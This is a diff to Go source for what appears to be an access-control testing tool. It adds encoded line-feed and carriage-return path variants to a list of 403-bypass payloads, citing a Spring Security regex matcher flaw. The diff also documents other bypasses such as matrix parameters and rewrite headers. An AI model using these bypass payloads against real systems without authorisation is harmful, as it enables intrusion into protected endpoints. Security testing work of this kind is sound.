@@ -31,7 +31,9 @@ const maxForbiddenTargets = 20
 //
 //   - the path written another way: a trailing / or /., a leading //, a
 //     matrix parameter (..;/ and ;/, which Tomcat and Spring drop), %2e
-//     segments, a URL-encoded space or tab, upper case, a .json suffix;
+//     segments, a URL-encoded space, tab, line feed, or carriage return
+//     (Spring Security's regex matchers, CVE-2022-22978), upper case, a
+//     .json suffix;
 //   - a front end's rewrite headers (X-Original-URL, X-Rewrite-URL) naming
 //     the path, on a request for /;
 //   - the client's address as loopback, in the headers proxies set
@@ -76,6 +78,10 @@ var bypasses = []bypass{
 	{name: "%2e segment", path: func(p string) string { return withLast(p, func(last string) string { return "%2e/" + last }) }},
 	{name: "encoded space", path: func(p string) string { return strings.TrimSuffix(p, "/") + "%20" }},
 	{name: "encoded tab", path: func(p string) string { return strings.TrimSuffix(p, "/") + "%09" }},
+	// Spring Security's regexMatchers before 5.6.4 (CVE-2022-22978): "."
+	// doesn't match a line break, so "/admin/.*" misses /admin/x%0a.
+	{name: "encoded line feed", path: func(p string) string { return strings.TrimSuffix(p, "/") + "%0a" }},
+	{name: "encoded carriage return", path: func(p string) string { return strings.TrimSuffix(p, "/") + "%0d" }},
 	{name: "upper case", path: func(p string) string { return withLast(p, strings.ToUpper) }},
 	{name: ".json suffix", path: func(p string) string { return strings.TrimSuffix(p, "/") + ".json" }},
 	{name: "X-Original-URL", path: func(string) string { return "/" },
